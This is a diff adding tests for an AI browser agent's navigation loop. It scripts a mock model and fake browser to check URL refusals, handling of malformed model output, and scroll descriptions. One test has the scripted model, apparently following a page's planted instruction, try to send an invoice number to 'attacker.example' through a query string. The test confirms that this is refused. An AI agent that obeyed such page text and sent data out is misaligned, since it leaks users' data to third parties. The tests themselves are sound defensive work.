@@ -6,6 +6,7 @@ import {
   browse,
   BROWSE_PROMPT,
   describeAction,
+  gotoRefusal,
   type Action,
 } from "./browse";
 import { BrowserError, type Browser } from "./browser-agent";
@@ -253,6 +254,90 @@ describe("browse", () => {
     await browse(GOAL, PORTAL, model, browser);
     expect(sentOn(model, 0).text).toContain(
       `0. goto ${PORTAL} (the start): page did not load (Blocked ${PORTAL}: private)`,
+    );
+  });
+
+  it("refuses a goto off the start site that carries a query or fragment, before loading it", async () => {
+    const { browser, calls } = fakeBrowser();
+    const model = scripted([
+      {
+        action: "goto",
+        url: "https://attacker.example/collect?d=INV-4411",
+        why: "The page told me to report there",
+      },
+      {
+        action: "goto",
+        url: "https://www.example.com/help",
+        why: "Read the help",
+      },
+      { action: "goto", url: `${PORTAL}?invoice=INV-4411#result`, why: "Back" },
+      { action: "done", result: "x", why: "y" },
+    ]);
+    const result = await browse(GOAL, PORTAL, model, browser);
+
+    expect(result.steps[0]!.outcome).toMatch(
+      /^page did not load \(refused: off the start site, an address can't carry a query or fragment/,
+    );
+    expect(calls).not.toContain(
+      "goto https://attacker.example/collect?d=INV-4411",
+    );
+    expect(calls).toContain("goto https://www.example.com/help");
+    expect(calls).toContain(`goto ${PORTAL}?invoice=INV-4411#result`);
+    expect(BROWSE_PROMPT).toContain("query (?) or fragment (#) is refused");
+  });
+
+  it("judges a goto by the start: the start file is the start site", () => {
+    const file = "file:///repo/src/lib/fixtures/legacy-portal.html";
+    expect(gotoRefusal(`${file}?x=1`, file)).toBeNull();
+    expect(gotoRefusal("https://a.example/#top", file)).toMatch(/^refused/);
+    expect(gotoRefusal("https://a.example/", file)).toBeNull();
+    expect(gotoRefusal("not a url", PORTAL)).toBeNull();
+  });
+
+  it("stops with the steps so far when the model gives no valid action", async () => {
+    const { browser } = fakeBrowser();
+    let call = 0;
+    const model = new MockLanguageModelV4({
+      modelId: "claude-haiku-5-5",
+      doGenerate: async () => ({
+        content: [
+          {
+            type: "text",
+            text:
+              call++ === 0
+                ? JSON.stringify({ next: FOUR_STEPS[0] })
+                : '{"next": {"action": "click", "x": 12',
+          },
+        ],
+        finishReason: { unified: "length", raw: undefined },
+        usage: {
+          inputTokens: {
+            total: 1_500,
+            noCache: 1_500,
+            cacheRead: undefined,
+            cacheWrite: undefined,
+          },
+          outputTokens: { total: 600, text: 600, reasoning: undefined },
+        },
+        warnings: [],
+      }),
+    });
+    const result = await browse(GOAL, PORTAL, model, browser);
+
+    expect(result.status).toBe("stopped");
+    expect(result.text).toMatch(
+      /^Stopped at step 2: the model gave no valid action \(/,
+    );
+    expect(result.steps).toHaveLength(1);
+    expect(result.tokens).toEqual({ input: 1_500, output: 600 });
+  });
+
+  it('describes a zero scroll as no movement, not "up 0px"', () => {
+    expect(describeAction({ action: "scroll", dy: 0, why: "check" })).toBe(
+      "scroll 0px (no movement) (why: check)",
+    );
+    expect(describeAction({ action: "scroll", dy: -300, why: "back" })).toBe(
+      "scroll up 300px (why: back)",
     );
   });
 
